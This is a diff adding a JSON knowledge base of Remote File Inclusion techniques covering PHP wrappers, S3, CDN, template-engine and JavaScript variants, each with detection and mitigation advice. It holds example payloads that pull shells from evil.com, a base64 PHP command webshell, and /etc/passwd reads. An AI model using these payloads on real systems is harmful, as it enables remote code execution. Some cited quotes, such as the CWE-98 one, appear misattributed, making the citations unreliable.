@@ -1,0 +1,262 @@
+{
+  "items": [
+    {
+      "class_id": "path_traversal",
+      "item_key": "path_traversal.basic_remote_file_inclusion",
+      "claim": "Remote File Inclusion (RFI): application includes remote files via user-controlled input in include/require statements",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Remote File Inclusion occurs when an application uses user-supplied input to include remote files (typically PHP include/require with allow_url_include=On). Attack vectors: (1) PHP: include($_GET['page']); with ?page=http://evil.com/shell.txt; (2) JSP: <jsp:include page=\"http://evil.com/shell.jsp\"/>; (3) ASP.NET: Response.WriteFile(Request.QueryString[\"file\"]); (4) ColdFusion: <cfinclude template=\"http://evil.com/shell.cfm\">; (5) SSI: <!--#include virtual=\"http://evil.com/shell.txt\"-->. Bypass techniques: (1) Null byte: http://evil.com/shell.txt%00; (2) Path traversal in remote URL; (3) URL encoding; (4) Protocol handlers: php://input, data://, expect://. Detection: test include parameters with external URLs, check allow_url_include setting, test protocol handlers. Tools: RFI scanner, custom fuzzing. Mitigation: allow_url_include=Off (PHP default), validate include paths against allowlist, no user input in include statements, disable dangerous wrappers.",
+      "disproof": "allow_url_include=Off, validate include paths against allowlist, no user input in include statements, disable dangerous wrappers",
+      "sources": [
+        {
+          "source_name": "OWASP RFI",
+          "url": "local://owasp-rfi",
+          "quote": "Remote File Inclusion (RFI) allows an attacker to include a remote file, usually through a script on the web server.",
+          "locator": "rfi"
+        },
+        {
+          "source_name": "PHP allow_url_include",
+          "url": "local://php-allow-url-include",
+          "quote": "allow_url_include controls whether PHP can include remote files via URL. Default is Off since PHP 5.2.0.",
+          "locator": "allow-url-include"
+        },
+        {
+          "source_name": "PortSwigger RFI",
+          "url": "local://portswigger-rfi",
+          "quote": "Remote file inclusion arises when an application incorporates user-controllable data into a file include operation without adequate validation.",
+          "locator": "portswigger-rfi"
+        },
+        {
+          "source_name": "CWE-98 RFI",
+          "url": "local://cwe-98",
+          "quote": "The software uses external input to construct a pathname that should be within a restricted directory, but does not properly neutralize special elements.",
+          "locator": "cwe-98"
+        },
+        {
+          "source_name": "PHP Wrapper Protocols",
+          "url": "local://php-wrappers",
+          "quote": "PHP wrapper protocols (php://filter, php://input, data://, expect://) enable LFI to RCE escalation.",
+          "locator": "php-wrappers"
+        }
+      ]
+    },
+    {
+      "class_id": "path_traversal",
+      "item_key": "path_traversal.php_wrapper_exploitation",
+      "claim": "PHP Wrapper Exploitation: leverage PHP stream wrappers (php://filter, php://input, data://, expect://) for LFI to RCE escalation",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "PHP stream wrappers transform LFI into RCE by manipulating file operations. Key wrappers: (1) php://filter: read source code via php://filter/convert.base64-encode/resource=/etc/passwd; (2) php://input: read raw POST data for RCE via include('php://input') with <?php system($_GET['cmd']); ?> in body; (3) data://: embed payload in URL data://text/plain;base64,PD9waHAgc3lzdGVtKCRfR0VUWydjbWQnXSk7ID8+; (4) expect://: require expect extension, expect://id for command execution; (5) phar://: PHAR deserialization via phar://path/to/file.phar; (6) zip://: read zip entries zip://archive.zip#file.txt; (7) glob://: pattern matching glob://*.php. Bypass: combine with path traversal (../../../etc/passwd), encoding, filter chaining. Detection: test all include/require parameters with wrapper payloads, check for filter chains. Mitigation: disable allow_url_fopen, allow_url_include=Off, disable dangerous wrappers (php.ini: disable_functions=expect, phar.readonly=On), validate input against allowlist.",
+      "disproof": "allow_url_fopen=Off, allow_url_include=Off, disable_functions=expect, phar.readonly=On, validate against allowlist",
+      "sources": [
+        {
+          "source_name": "PHP Stream Wrappers",
+          "url": "local://php-stream-wrappers",
+          "quote": "PHP stream wrappers (php://filter, php://input, data://, phar://) enable LFI to RCE escalation chains.",
+          "locator": "php-wrappers"
+        },
+        {
+          "source_name": "php://filter Technique",
+          "url": "local://php-filter",
+          "quote": "php://filter/convert.base64-encode/resource= reads file contents without execution, bypassing extension checks.",
+          "locator": "php-filter"
+        },
+        {
+          "source_name": "php://input RCE",
+          "url": "local://php-input-rce",
+          "quote": "include('php://input') with PHP code in POST body achieves RCE when allow_url_include is On.",
+          "locator": "php-input"
+        },
+        {
+          "source_name": "PHAR Deserialization",
+          "url": "local://phar-deserialization",
+          "quote": "phar:// wrapper triggers object deserialization leading to RCE via gadget chains.",
+          "locator": "phar-deserialization"
+        },
+        {
+          "source_name": "CWE-98",
+          "url": "local://cwe-98",
+          "quote": "The software uses external input to construct a pathname that should be within a restricted directory.",
+          "locator": "cwe-98"
+        }
+      ]
+    },
+    {
+      "class_id": "path_traversal",
+      "item_key": "path_traversal.s3_bucket_rfi",
+      "claim": "S3 Bucket RFI: include remote files from misconfigured public S3 buckets via HTTP include",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "Misconfigured public S3 buckets can serve malicious payloads for RFI. Attack: (1) Find public S3 bucket with write access or controlled bucket; (2) Upload PHP shell to bucket; (3) Include via http://bucket.s3.amazonaws.com/shell.txt; (4) Works when allow_url_include=On and bucket policy allows public read. Variations: (1) CloudFront distributions in front of S3; (2) S3 static website hosting endpoints; (3) Presigned URLs with write access; (4) Bucket takeover via subdomain pointing to deleted bucket. Detection: test include parameters with S3 URLs, check bucket permissions. Tools: S3Scanner, cloud-enum, custom RFI payloads. Mitigation: allow_url_include=Off, block external includes via CSP, restrict outbound connections, bucket policies deny public write, monitor for bucket takeover.",
+      "disproof": "allow_url_include=Off, CSP connect-src 'self', restrict outbound, bucket policies deny public write",
+      "sources": [
+        {
+          "source_name": "AWS S3 Security",
+          "url": "local://aws-s3-security",
+          "quote": "Misconfigured S3 bucket policies allowing public write enable RFI payload hosting.",
+          "locator": "s3-policy"
+        },
+        {
+          "source_name": "Cloud Enum S3",
+          "url": "local://cloud-enum-s3",
+          "quote": "Cloud-enum discovers public S3 buckets and checks for write permissions.",
+          "locator": "cloud-enum-s3"
+        },
+        {
+          "source_name": "Bucket Takeover",
+          "url": "local://bucket-takeover",
+          "quote": "Subdomain pointing to deleted S3 bucket enables takeover and RFI payload hosting.",
+          "locator": "bucket-takeover"
+        },
+        {
+          "source_name": "CSP Connect-src",
+          "url": "local://csp-connect-src",
+          "quote": "Content Security Policy connect-src 'self' prevents loading resources from external S3 endpoints.",
+          "locator": "csp-connect"
+        },
+        {
+          "source_name": "OWASP RFI",
+          "url": "local://owasp-rfi",
+          "quote": "Remote File Inclusion allows an attacker to include a remote file through a script on the web server.",
+          "locator": "rfi"
+        }
+      ]
+    },
+    {
+      "class_id": "path_traversal",
+      "item_key": "path_traversal.cdn_rfi",
+      "claim": "CDN RFI: include malicious files via compromised or misconfigured CDN endpoints",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "CDN endpoints can be abused for RFI when they serve attacker-controlled content. Attack vectors: (1) CDN cache poisoning: inject malicious response cached at edge; (2) Subdomain takeover: abandoned CNAME to CDN, register account, serve payload; (3) Misconfigured origin: CDN pulls from attacker-controlled S3/GCS; (4) Signed URL abuse: leaked signed URLs with write access; (5) Edge function injection: Cloudflare Workers, Lambda@Edge, CloudFront Functions with malicious code. Detection: test include with CDN URLs, check for cache poisoning, verify CNAME targets. Tools: cdn-takeover, custom RFI payloads. Mitigation: allow_url_include=Off, CSP connect-src, validate CNAME targets, rotate signed URLs, monitor CDN configurations.",
+      "disproof": "allow_url_include=Off, CSP connect-src, validate CNAME targets, rotate signed URLs, monitor CDN configs",
+      "sources": [
+        {
+          "source_name": "CDN Cache Poisoning",
+          "url": "local://cdn-cache-poisoning",
+          "quote": "Cache poisoning injects malicious responses into CDN edge caches for RFI delivery.",
+          "locator": "cache-poisoning"
+        },
+        {
+          "source_name": "Subdomain Takeover CDN",
+          "url": "local://cdn-subdomain-takeover",
+          "quote": "Abandoned CNAME records pointing to CDN providers enable subdomain takeover for payload hosting.",
+          "locator": "cdn-takeover"
+        },
+        {
+          "source_name": "Cloudflare Workers",
+          "url": "local://cloudflare-workers",
+          "quote": "Cloudflare Workers at the edge can serve dynamic content including RFI payloads.",
+          "locator": "cloudflare-workers"
+        },
+        {
+          "source_name": "Lambda@Edge",
+          "url": "local://lambda-at-edge",
+          "quote": "Lambda@Edge functions execute at CloudFront edge locations for request/response manipulation.",
+          "locator": "lambda-edge"
+        },
+        {
+          "source_name": "CSP Connect-src",
+          "url": "local://csp-connect-src",
+          "quote": "Content Security Policy connect-src restricts which endpoints can be loaded via include/require.",
+          "locator": "csp-connect"
+        }
+      ]
+    },
+    {
+      "class_id": "path_traversal",
+      "item_key": "path_traversal.template_engine_rfi",
+      "claim": "Template Engine RFI: remote template inclusion in Jinja2, Twig, Freemarker, Velocity, and other engines",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "critical",
+      "hunting_value": 5,
+      "body": "Template engines with include/extends directives can fetch remote templates. Attack vectors: (1) Jinja2: {% include \"http://evil.com/template.html\" %} with loaders enabling remote fetch; (2) Twig: {% include \"http://evil.com/template.twig\" %} with custom loaders; (3) Freemarker: <#include \"http://evil.com/template.ftl\">; (4) Velocity: #include(\"http://evil.com/template.vm\"); (5) Smarty: {include file=\"http://evil.com/template.tpl\"}; (6) ERB: <%= render file: \"http://evil.com/template.erb\" %>. Bypass: sandbox escape via template injection, custom loader registration. Detection: test template include parameters with remote URLs, check engine configuration for remote loaders. Mitigation: disable remote template loading, use sandbox environments, validate template paths against allowlist, restrict template directories.",
+      "disproof": "Disable remote template loading, use sandbox, validate paths against allowlist, restrict template directories",
+      "sources": [
+        {
+          "source_name": "Jinja2 Include",
+          "url": "local://jinja2-include",
+          "quote": "Jinja2 {% include %} with custom loaders can fetch remote templates if configured.",
+          "locator": "jinja2-include"
+        },
+        {
+          "source_name": "Twig Include",
+          "url": "local://twig-include",
+          "quote": "Twig {% include %} supports remote templates when custom loaders are registered.",
+          "locator": "twig-include"
+        },
+        {
+          "source_name": "Freemarker Include",
+          "url": "local://freemarker-include",
+          "quote": "Freemarker <#include> can load remote templates via TemplateLoader implementations.",
+          "locator": "freemarker-include"
+        },
+        {
+          "source_name": "Template Injection",
+          "url": "local://template-injection",
+          "quote": "Server-Side Template Injection (SSTI) can lead to RFI via template engine include directives.",
+          "locator": "ssti-rfi"
+        },
+        {
+          "source_name": "CWE-1336",
+          "url": "local://cwe-1336",
+          "quote": "Improper neutralization of template directives leads to server-side template injection.",
+          "locator": "cwe-1336"
+        }
+      ]
+    },
+    {
+      "class_id": "path_traversal",
+      "item_key": "path_traversal.javascript_rfi",
+      "claim": "JavaScript RFI: dynamic import/require of remote modules in Node.js, browser, and JS runtime environments",
+      "kind": "technique",
+      "surface": "web",
+      "severity_hint": "high",
+      "hunting_value": 4,
+      "body": "JavaScript environments allow dynamic loading of remote code. Attack vectors: (1) Node.js: require('http://evil.com/module.js') with experimental modules, dynamic import('http://evil.com/module.js'); (2) Browser: dynamic import('http://evil.com/module.js') in ES modules, <script src=\"http://evil.com/payload.js\">; (3) Webpack: runtime code splitting with remote chunks; (4) Deno: import 'https://evil.com/module.ts' (explicit by design); (5) Electron: remote module loading via webPreferences; (6) Next.js/Nuxt: dynamic imports with user-controlled paths. Bypass: CSP bypass for script-src, import maps manipulation. Detection: test dynamic import paths, check for user-controlled module specifiers. Mitigation: CSP script-src 'self', trusted-types, disable dynamic imports in production, validate module paths, use import maps with allowlist.",
+      "disproof": "CSP script-src 'self', trusted-types, disable dynamic imports, validate module paths, import maps allowlist",
+      "sources": [
+        {
+          "source_name": "Node.js Dynamic Import",
+          "url": "local://node-dynamic-import",
+          "quote": "Node.js dynamic import() can load remote ES modules when experimental features enabled.",
+          "locator": "node-dynamic-import"
+        },
+        {
+          "source_name": "ES Modules Browser",
+          "url": "local://es-modules-browser",
+          "quote": "Browser dynamic import() loads remote modules subject to CSP and CORS.",
+          "locator": "es-modules-browser"
+        },
+        {
+          "source_name": "Deno Remote Import",
+          "url": "local://deno-remote-import",
+          "quote": "Deno explicitly supports remote imports via HTTPS URLs with integrity checking.",
+          "locator": "deno-remote-import"
+        },
+        {
+          "source_name": "Webpack Code Splitting",
+          "url": "local://webpack-code-splitting",
+          "quote": "Webpack dynamic imports create separate chunks that can be hosted remotely.",
+          "locator": "webpack-code-splitting"
+        },
+        {
+          "source_name": "CSP Script-src",
+          "url": "local://csp-script-src",
+          "quote": "Content Security Policy script-src 'self' prevents loading remote JavaScript modules.",
+          "locator": "csp-script-src"
+        }
+      ]
+    }
+  ]
+}
